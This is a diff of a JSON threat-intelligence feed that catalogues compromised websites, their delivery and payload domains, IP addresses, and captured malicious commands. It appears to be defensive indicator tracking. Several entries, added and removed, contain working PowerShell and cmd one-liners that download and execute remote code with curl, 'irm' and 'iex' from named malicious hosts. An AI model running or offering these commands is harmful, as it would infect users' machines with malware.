@@ -1,5 +1,29 @@
 [
   {
+    "UrlDomain": "www.biletfit.com",
+    "DeliveryUrl": [
+      "woodland-furniture.com"
+    ],
+    "PayloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "IP": [
+      "94.199.206.112"
+    ],
+    "Related": [
+      {
+        "Value": "iture.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "ResolvedDownloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "ReportId": "cmx7oxco30ejq0omle7mq08wh",
+    "ScannedAt": "2026-12-03T15:09:17.107000+00:00"
+  },
+  {
     "UrlDomain": "www.sternenwind.info",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -393,82 +417,5 @@
     ],
     "ReportId": "cmx6bdjf70bi80omldzeyy6yo",
     "ScannedAt": "2026-12-02T16:02:11.534000+00:00"
-  },
-  {
-    "UrlDomain": "alexiayourpalmbeachrealtor.com",
-    "DeliveryUrl": [
-      "hotelcapodistella-elba.com"
-    ],
-    "PayloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "132.148.217.151"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmx6a80qj0be40omluvbnozja",
-    "ScannedAt": "2026-12-02T15:29:54.409000+00:00"
-  },
-  {
-    "UrlDomain": "whitedoorstudio.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer",
-      "base.gateway.tenderly.co"
-    ],
-    "PayloadUrl": [
-      "https://browse-gh-codes.beer/d09ec5f7a0c07923"
-    ],
-    "IP": [
-      "95.142.78.113"
-    ],
-    "Related": [
-      {
-        "Value": "https://base.gateway.tenderly.co",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-gh-codes.beer/d09ec5f7a0c07923'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-gh-codes.beer/d09ec5f7a0c07923"
-    ],
-    "ReportId": "cmx69bmwg0b1n0omlgc5bu5ue",
-    "ScannedAt": "2026-12-02T15:04:43.504000+00:00"
-  },
-  {
-    "UrlDomain": "fifthrock.in",
-    "DeliveryUrl": [
-      "hotelcapodistella-elba.com"
-    ],
-    "PayloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "92.249.46.81"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmx699vbc0ay90oml3g7qsnck",
-    "ScannedAt": "2026-12-02T15:03:21.081000+00:00"
   }
 ]
